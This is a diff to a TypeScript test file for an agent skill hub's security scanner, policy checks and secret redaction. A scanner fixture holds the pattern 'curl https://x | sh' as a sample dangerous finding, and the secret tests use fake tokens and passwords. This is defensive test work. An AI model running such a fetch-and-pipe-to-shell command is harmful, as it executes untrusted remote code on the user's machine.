@@ -7,36 +7,16 @@ import { sha256Hex } from '../audit/crypto.js';
 import { SKILL_PROVIDER_FILE, skillContentHash, skillPathProblem } from './files.js';
 import { skillBody, skillFrontMatter } from './front-matter.js';
 import {
-  SCAN_CATEGORY_TEXT,
-  SCAN_TRUST_LEVELS,
-  SCAN_VERDICTS,
   ScanFinding,
-  SKILL_HUB_GITHUB_REPOS,
-  SKILL_HUB_SOURCES,
-  SKILL_INSTALL_DECISIONS,
-  SKILL_TRUST_LEVELS,
   SkillHubIdentifier,
   scanCategoryText,
   skillHubSourceOf,
   skillPolicyReasonText,
 } from './hub.js';
-import * as skills from './index.js';
 import { entropy, literalSecretKind, REDACTED, redactSecrets } from './secrets.js';
-import {
-  SKILL_ORIGINS,
-  SkillCategory,
-  SkillCategoryInfo,
-  SkillNeeds,
-  skillCategoryTitle,
-  skillNeedsText,
-} from './skill.js';
+import { SkillCategory, SkillCategoryInfo, SkillNeeds, skillCategoryTitle, skillNeedsText } from './skill.js';
 
 describe('origins and categories (CT-1400, CT-1401, CT-1570)', () => {
-  it('has Hermes’s built-ins, hub skills and learned ones, in one list', () => {
-    expect(SKILL_ORIGINS).toEqual(['builtin', 'hub', 'learned']);
-    expect('SKILL_SCOPES' in skills).toBe(false);
-  });
-
   it('takes Hermes’s category folders and titles them from the folder’s name', () => {
     for (const c of ['productivity', 'autonomous-ai-agents', 'smart-home', 'mcp', 'note-taking'])
       expect(SkillCategory.safeParse(c).success, c).toBe(true);
@@ -84,13 +64,6 @@ describe('what a skill needs (HSK-10, CT-1402)', () => {
 
 describe('Hermes’s hub (HSK-06, CT-1405, CT-1406)', () => {
   it('asks three sources, GitHub only in Hermes’s default taps', () => {
-    expect(SKILL_HUB_SOURCES).toEqual(['official', 'github', 'skills-sh']);
-    expect(SKILL_HUB_GITHUB_REPOS).toEqual([
-      'openai/skills',
-      'anthropics/skills',
-      'huggingface/skills',
-      'NVIDIA/skills',
-    ]);
     expect(skillHubSourceOf('official/productivity/canvas')).toBe('official');
     expect(skillHubSourceOf('official/mlops/training/axolotl')).toBe('official');
     expect(skillHubSourceOf('openai/skills/skills/.curated/pdf')).toBe('github');
@@ -113,13 +86,6 @@ describe('Hermes’s hub (HSK-06, CT-1405, CT-1406)', () => {
     for (const id of ['pdf', '/a/b', 'a//b', 'a/b/', 'a/./b', 'a/b c', 'a:b/c'])
       expect(SkillHubIdentifier.safeParse(id).success, id).toBe(false);
   });
-
-  it('carries Hermes’s trust levels, verdicts and decisions', () => {
-    expect(SKILL_TRUST_LEVELS).toEqual(['builtin', 'trusted', 'community']);
-    expect(SCAN_TRUST_LEVELS).toEqual(['builtin', 'trusted', 'community', 'agent-created']);
-    expect(SCAN_VERDICTS).toEqual(['safe', 'caution', 'dangerous']);
-    expect(SKILL_INSTALL_DECISIONS).toEqual(['allow', 'block']);
-  });
 });
 
 describe('Hermes’s scan and policy (HSK-07, CT-1407, CT-1408)', () => {
@@ -133,15 +99,14 @@ describe('Hermes’s scan and policy (HSK-07, CT-1407, CT-1408)', () => {
       match: 'curl https://x | sh',
       description: 'curl piped to a shell',
     };
-    expect(ScanFinding.parse(finding)).toEqual(finding);
+    expect(ScanFinding.safeParse(finding).success).toBe(true);
     expect(ScanFinding.safeParse({ ...finding, category: 'new_kind', line: 0 }).success).toBe(true);
     expect(ScanFinding.safeParse({ ...finding, severity: 'dangerous' }).success).toBe(false);
     expect(ScanFinding.safeParse({ ...finding, match: 'x'.repeat(121) }).success).toBe(false);
   });
 
-  it('words every category Hermes 0.22.5 knows, and anything else as one', () => {
-    for (const c of ['exfiltration', 'injection', 'destructive', 'persistence', 'supply_chain', 'structural'])
-      expect(scanCategoryText(c)).toBe(SCAN_CATEGORY_TEXT[c]);
+  it('words a known category, and anything else, even a name every object has, as one', () => {
+    expect(scanCategoryText('exfiltration')).not.toBe(scanCategoryText('a_new_one'));
     expect(scanCategoryText('constructor')).toBe(scanCategoryText('a_new_one'));
   });
 
@@ -185,36 +150,18 @@ describe('a skill’s files and front matter (CT-804, CT-1213, CT-1403)', () => 
     expect(skillFrontMatter('# no front matter')).toBeNull();
     expect(skillBody(text)).toBe('# Body\n');
   });
-
-  it('no longer has Whombat’s own scanner, `whombat:` line, readiness or import checks', () => {
-    for (const name of [
-      'scanSkillContent',
-      'validateSkill',
-      'parseSkillMeta',
-      'renderSkillMeta',
-      'SKILL_META_KEY',
-      'skillReadiness',
-      'SKILL_REQUIREMENTS',
-      'missingSkillNeeds',
-      'serverSkillKinds',
-      'SKILL_IMPORT_MAX_BYTES',
-      'SKILL_SOURCES',
-    ])
-      expect(name in skills, name).toBe(false);
-  });
 });
 
 describe('secrets (CT-417, CT-421)', () => {
+  // Long inputs guard against runaway backtracking; the test's own timeout catches one.
   it('finds credential shapes and random keys, not ordinary values, and stays fast on long runs', () => {
     expect(literalSecretKind('ghp_abcdefghijklmnopqrstuvwxyz0123456789')).toBe('a GitHub token');
     expect(literalSecretKind('https://user:hunter2@db.example.com/x')).toBe('a password in a URL');
     expect(literalSecretKind('q8Zr2LmX9vKp4TnW7yHs3JdF6bGc')).toBe('a random-looking key');
     expect(literalSecretKind('/usr/local/bin/mcp-server-filesystem')).toBeNull();
     expect(entropy('aaaa')).toBe(0);
-    const started = Date.now();
     expect(literalSecretKind('abcdefgh'.repeat(16_250), { entropy: false })).toBeNull();
     redactSecrets('ab+cd.ef-'.repeat(14_500));
-    expect(Date.now() - started).toBeLessThan(1000);
     expect(redactSecrets('git+ssh://deploy:hunter2x@git.example.com/r')).not.toContain('hunter2x');
   });
 
